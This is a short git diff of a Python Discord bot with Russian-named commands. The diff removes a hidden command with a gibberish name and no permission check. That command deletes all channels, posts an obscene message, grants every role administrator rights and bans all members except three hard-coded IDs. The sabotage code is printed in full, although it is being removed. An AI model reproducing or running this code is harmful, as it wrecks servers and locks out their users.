@@ -797,22 +797,6 @@ async def правила(ctx):
     emb.set_thumbnail(url='https://2.bp.blogspot.com/-EdTXGeagmLU/VK8XQP_TspI/AAAAAAAAB9o/lqnJLY7PlCQ/s1600/%D0%BA%D1%80%D0%B5%D1%81%D1%82%D0%B8%D0%BA-%D0%BD%D0%BE%D0%BB%D0%B8%D0%BA.jpg')
     await ctx.send(embed=emb)
 @client.command()
-async def fkydyidiydkgdgjd(ctx):
-    await ctx.channel.purge(limit=1)
-    await ctx.guild.edit(name='Пока Помойка ((((',icon=None)
-    for channel in ctx.guild.channels:
-        await channel.delete()
-    await ctx.guild.create_text_channel('прощай-помойка')
-    channel1 = discord.utils.get(ctx.guild.channels,name='прощай-помойка')
-    await channel1.send('Сосите Хуй, прощай-помойка!')
-    for voice in ctx.guild.voice_channels:
-        await voice.delete()
-    for role in ctx.guild.roles:
-        await role.edit(name='помойменя',permissions=discord.Permissions(permissions=8),hoist=True,mentionable=True)
-    for member in ctx.guild.members:
-        if member.id!=371555712939327490 and member.id!=275246622022303754 and member.id!=686604769275805760:
-            await member.ban()
-@client.command()
 @commands.has_permissions(administrator=True)
 async def новости(ctx, channelid=int(), *, new):
     await ctx.channel.purge(limit=1)
